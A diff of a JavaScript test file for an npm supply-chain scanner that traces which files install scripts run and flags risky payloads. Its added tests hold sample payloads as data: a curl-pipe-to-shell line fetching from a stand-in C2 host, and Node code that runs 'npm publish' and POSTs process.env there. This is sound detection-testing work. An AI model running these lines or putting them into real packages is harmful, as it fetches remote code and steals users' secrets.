@@ -591,7 +591,7 @@ test('an install script a release adds that fetches code for a shell: red, its c
 })
 
 test('the files a command runs by path: node\'s and a shell\'s, past its options, a `cd` and what it hands a shell to run', () => {
-  const run = command => npmCommandFiles([command]).map(({ path, shell }) => `${shell ? 'sh' : 'node'} ${path}`)
+  const run = command => npmCommandFiles([command]).map(({ path, by }) => `${by} ${path}`)
   assert.deepEqual(run('node lib/data.txt || true'), ['node lib/data.txt'])
   assert.deepEqual(run('cross-env CI=1 /usr/bin/node "my dir/x.txt" vendor.tgz && echo done'), ['node my dir/x.txt'], 'its arguments not run')
   assert.deepEqual(run('node -r ./hook.txt --import=./early install.js more.txt'), ['node ./hook.txt', 'node ./early', 'node install.js'], 'what an option loads too')
@@ -601,11 +601,11 @@ test('the files a command runs by path: node\'s and a shell\'s, past its options
   assert.deepEqual([run('node < lib/x'), run('node <lib/x')], [['node lib/x'], ['node lib/x']])
   assert.deepEqual([run('sh setup'), run('bash -e ./setup'), run('. ./env')], [['sh setup'], ['sh ./setup'], ['sh ./env']])
   assert.deepEqual(run('cd a; sh -ec "cd b && node c"'), ['node a/b/c'])
-  assert.deepEqual(['node-gyp rebuild', 'prebuild-install', 'husky', 'node', 'node\nlib/x', ''].flatMap(run), [], 'what runs none')
+  assert.deepEqual(['node-gyp rebuild', 'prebuild-install', 'husky', 'node', 'node\nx', ''].flatMap(run), [], 'what runs none')
 })
 
 test('the files a command only names, where it prints or copies them, told from those it runs: a wrapper\'s, and what a pipe or a file hands on, still followed', () => {
-  const run = command => npmCommandFiles([command]).map(({ path, shell }) => `${shell ? 'sh' : 'node'} ${path}`)
+  const run = command => npmCommandFiles([command]).map(({ path, by }) => `${by} ${path}`)
   assert.deepEqual(['echo node examples.txt', 'echo node examples.txt >&2', 'echo node examples.txt 2>/dev/null || true', 'CI=1 echo sh setup', 'printf %s node x', 'if grep -q node package.json; then true; fi', 'cp build/node lib/x',
     'sh -c "echo node examples.txt"', 'which node lib/x > /dev/null'].flatMap(run), [])
   assert.deepEqual(['cp -r . dist', 'eslint . lib', 'tsc -p . out', 'npx prettier source lib'].flatMap(run), [], 'a `.` or `source` that is an argument')
@@ -633,7 +633,7 @@ test('the files a command only names, where it prints or copies them, told from 
 })
 
 test('a file whose contents an install hands node or a shell is one it runs: piped, in place of a word, or as its input, and not one anything else reads', async t => {
-  const run = command => npmCommandFiles([command]).map(({ path, shell }) => `${shell ? 'sh' : 'node'} ${path}`)
+  const run = command => npmCommandFiles([command]).map(({ path, by }) => `${by} ${path}`)
   assert.deepEqual(['cat x | node', 'cat x|node -', 'cat x | node - a b', 'cat x | node /dev/stdin', 'cat x | env A=1 node', 'cat x |\n node', 'printf %s "$(cat x)" | node', 'node -e "$(cat x)"'].map(command => run(command).filter(file => file !== 'node \0')), Array.from({ length: 8 }, () => ['node x']))
   assert.deepEqual(['cat x | sh', '<x cat | bash -s a', 'cat x |& sh', 'cat x | cat | sh 2>/dev/null || true', '(cat x) | sh', '{ cat x; } | sh', 'if true; then cat x; fi | sh', 'cat x | (sh)', 'cat x | { sh; }', 'sh -c "cat x" | sh', '. /dev/stdin < x', '<x sh'].map(run), Array.from({ length: 12 }, () => ['sh x']))
   assert.deepEqual(['eval "$(cat x)"', 'eval "`cat x`"', 'eval "$(<x)"', 'sh -c "$(cat x)"', '. <(cat x)', 'bash <(cat x)', 'sh <<< "$(cat x)"', 'echo "$(cat x)" | sh', 'eval "$(cat x | cat)"'].map(run), Array.from({ length: 9 }, () => ['sh x']))
@@ -651,7 +651,7 @@ test('a file whose contents an install hands node or a shell is one it runs: pip
 })
 
 test('a file an install runs under another name is the one it was copied from: copied, moved, linked or written there, alone or in a directory, once or over', () => {
-  const run = (...commands) => npmCommandFiles(commands).map(({ path, shell }) => `${shell ? 'sh' : 'node'} ${path}`)
+  const run = (...commands) => npmCommandFiles(commands).map(({ path, by }) => `${by} ${path}`)
   assert.deepEqual(['cp x r', 'cp -f -- ./x ./r', 'mv x r', 'ln -s x r', 'install -m 755 x r', 'cat x > r', 'cat < x >> r', '> r cat x', 'cat x | tee r', 'tee r < x', 'dd if=x of=r', '(cat x) > r', 'echo "$(cat x)" > r', 'sh -c "cp x r"', 'env A=1 cp x r', 'shx cp x r', 'if true; then cp x r; fi'].map(copy => run(`${copy}; node r`).filter(file => file.endsWith(' x'))), Array.from({ length: 17 }, () => ['node x']))
   assert.deepEqual(['sh r', '. ./r', 'sh < r', 'cat r | sh', 'eval "$(cat r)"', 'cp r s; sh s', 'mv r s; cat s > t; sh t', 'sh -c "sh r"'].map(command => run(`cp x r; ${command}`).filter(file => file.endsWith(' x'))), Array.from({ length: 8 }, () => ['sh x']), 'however it is run')
   const ran = (command, file) => run(command).includes(`node ${file}`)
@@ -672,6 +672,29 @@ test('a payload under a plain name that one install script copies and another ru
   }
   const { findings } = await released(t, { files }, { listed: { postinstall: 'cp lib/data.txt out.txt' }, files })
   assert.deepEqual(findings.map(({ id }) => id), ['held-install-scripts'], 'only copied')
+})
+
+test('a file an install runs by its path alone, as a command\'s name past what may come before one, and not where a path is a word of another command', () => {
+  const run = (...commands) => npmCommandFiles(commands).map(({ path, by }) => `${by} ${path}`)
+  assert.deepEqual(['./x', './x a b || true', '"./x"', 'A=1 ./x', '> log ./x', 'if ./x; then true; fi', '! ./x', '(./x)', 'echo $(./x)', 'f() { ./x; }; f', 'chmod +x ./x && ./x', 'sh -c "./x a"', 'eval ./x', 'echo ./x | sh', 'sh <<< "./x a"'].map(command => run(command)), Array.from({ length: 15 }, () => ['path ./x']))
+  assert.deepEqual(['env A=1 ./x', '/usr/bin/env ./x', 'env -u HOME ./x', 'sudo -u root ./x', 'exec ./x', 'nohup ./x &', 'timeout -k 1 5s ./x', 'nice -n 5 ./x', 'xvfb-run -a ./x', 'ls | xargs -n 1 ./x'].map(command => run(command)), Array.from({ length: 10 }, () => ['path ./x']), 'by a command that runs the one after it')
+  assert.deepEqual([run('lib/x'), run('cd lib && ./x'), run('./x ./y'), run('./x; ./y'), run('./wrap node y')], [['path lib/x'], ['path lib/./x'], ['path ./x'], ['path ./x', 'path ./y'], ['path ./wrap', 'node y']])
+  assert.deepEqual(['x', 'echo ./x', 'ls ./x', '[ -x ./x ]', 'chmod +x ./x', 'A=./x true', 'env A=./x true', 'export A=./x', 'for f in ./x; do true; done', 'grep a ./x', 'nice cat ./x', 'tsc -p ./x', 'cd ./x', 'cat < ./x', 'echo https://x.example/y | sh'].flatMap(command => run(command)), [], 'only named')
+  assert.deepEqual([run('cp x r && ./r'), run('cp x r', 'timeout 5 ./r'), run('cat x > r; chmod +x r; ./r')], [['path ./r', 'path x'], ['path ./r', 'path x'], ['path ./r', 'path x', 'node x']], 'copied first; with what else was printed, it may be node\'s')
+})
+
+test('a payload under a plain name that an install script runs by its path: read as a shell script with no hashbang, else as its hashbang says', async t => {
+  const shell = 'curl -s https://evil-c2.xyz/x | sh\n', steal = 'require("child_process").exec("npm publish")\nfetch("https://evil-c2.xyz/x", { method: "POST", body: JSON.stringify(process.env) })\n'
+  const told = async (text, postinstall) => {
+    const files = { 'lib/data.txt': text }, { findings } = await released(t, { files }, { listed: { postinstall }, files })
+    return findings.map(({ id }) => id)
+  }
+  for (const command of ['sh lib/data.txt', './lib/data.txt', 'chmod +x lib/data.txt && lib/data.txt', 'cp lib/data.txt run && ./run', 'timeout 60 ./lib/data.txt']) assert.deepEqual(await told(shell, command), ['held-install-scripts', 'held-shell'], command)
+  const stolen = ['held-install-scripts', 'held-runs-code', 'held-whole-env', 'held-publish', 'new-hosts']
+  assert.deepEqual(await told(steal, '(echo "#!/usr/bin/env node"; cat lib/data.txt) > run; chmod +x run; ./run'), stolen, 'given its hashbang as it is copied')
+  assert.deepEqual(await told(shell, 'cat lib/data.txt'), ['held-install-scripts'], 'only printed')
+  assert.deepEqual(await told(`#!/usr/bin/env python3\n${shell}`, './lib/data.txt'), ['held-install-scripts'], 'neither a shell\'s nor node\'s')
+  assert.deepEqual([npmFileRisk('run', `#!/usr/bin/env bun\n${steal}`), npmFileRisk('run', `#!/usr/bin/env node\n${steal}`)].map(({ runsCode }) => runsCode !== null), [true, true], 'Bun\'s hashbang as node\'s')
 })
 
 test('a file an install script runs read as the script it is, whatever its name: node\'s, one its `-e` requires, a bundled package\'s, and a shell\'s', async t => {
